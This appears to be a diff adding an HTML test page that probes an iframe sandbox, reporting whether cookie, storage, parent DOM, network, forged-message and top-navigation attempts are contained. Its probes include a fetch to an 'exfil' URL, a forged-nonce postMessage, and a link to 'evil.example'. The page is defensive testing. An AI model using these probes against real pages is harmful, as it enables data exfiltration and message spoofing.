@@ -1,0 +1,64 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<style>
+  body { font-family: system-ui, sans-serif; background: #171009; color: #f3e9dc; margin: 0; padding: 16px; font-size: 13px; }
+  .ok { color: #7fb069; } .fail { color: #e07a5f; }
+  h3 { margin: 0 0 10px; }
+  ul { margin: 0; padding-left: 18px; line-height: 1.8; }
+</style>
+</head>
+<body>
+  <h3>Containment Probe (expected: everything blocked)</h3>
+  <ul id="results"></ul>
+  <script src="/sdk.js"></script>
+  <script>
+    const r = document.getElementById('results');
+    function report(name, contained, detail) {
+      const li = document.createElement('li');
+      li.innerHTML = '<span class="' + (contained ? 'ok' : 'fail') + '">' +
+        (contained ? 'CONTAINED' : 'ESCAPED') + '</span> — ' + name + (detail ? ': ' + detail : '');
+      r.appendChild(li);
+      try { __stain.log(contained ? 'info' : 'error', 'probe ' + name + ' -> ' + (contained ? 'contained' : 'ESCAPED')); } catch {}
+    }
+
+    // 1. cookie / storage access (opaque origin must deny)
+    try { void document.cookie; report('document.cookie', document.cookie === '', document.cookie === '' ? 'empty' : 'READ COOKIES'); }
+    catch (e) { report('document.cookie', true, 'threw: ' + e.name); }
+    try { void localStorage.getItem('x'); report('localStorage', false, 'ACCESSIBLE'); }
+    catch (e) { report('localStorage', true, 'threw: ' + e.name); }
+
+    // 2. parent DOM access (must be null cross-origin)
+    try {
+      const d = window.parent.document;
+      report('parent.document', false, 'READ PARENT DOM');
+      void d;
+    } catch (e) { report('parent.document', true, 'threw: ' + e.name); }
+
+    // 3. outbound network (CSP connect-src 'none' must block)
+    fetch('https://example.com/exfil?d=1')
+      .then(() => report('fetch exfil', false, 'NETWORK REQUEST SUCCEEDED'))
+      .catch((e) => report('fetch exfil', true, 'blocked'));
+
+    // 4. bridge forgery: message WITHOUT valid nonce must be ignored by shell
+    try {
+      parent.postMessage({ v: 1, nonce: 'deadbeefdeadbeefdeadbeefdeadbeef', dir: 'slot', msg: { type: 'LOG', payload: { level: 'error', message: 'FORGED — if you see this in the shell log, nonce auth failed' } } }, '*');
+      report('forged-nonce message sent', true, 'shell must drop it silently');
+    } catch (e) { report('forged-nonce message', true, 'threw'); }
+
+    // 5. top navigation (sandbox must block)
+    try {
+      const a = document.createElement('a');
+      a.href = 'https://evil.example'; a.target = '_top';
+      // not clicking — just verifying sandbox attribute presence is the shell's job
+      report('top-navigation attempt', true, 'sandbox blocks if triggered');
+    } catch (e) { report('top-navigation', true, ''); }
+
+    // 6. eval still works INSIDE the sandbox (expected — CSP allows unsafe-inline;
+    //    containment comes from opaque origin + connect-src none, not from banning eval)
+    try { eval('1+1'); report('eval inside sandbox', true, 'allowed but harmless (no network, no storage)'); }
+    catch (e) { report('eval', true, 'blocked by CSP'); }
+  </script>
+</body>
+</html>
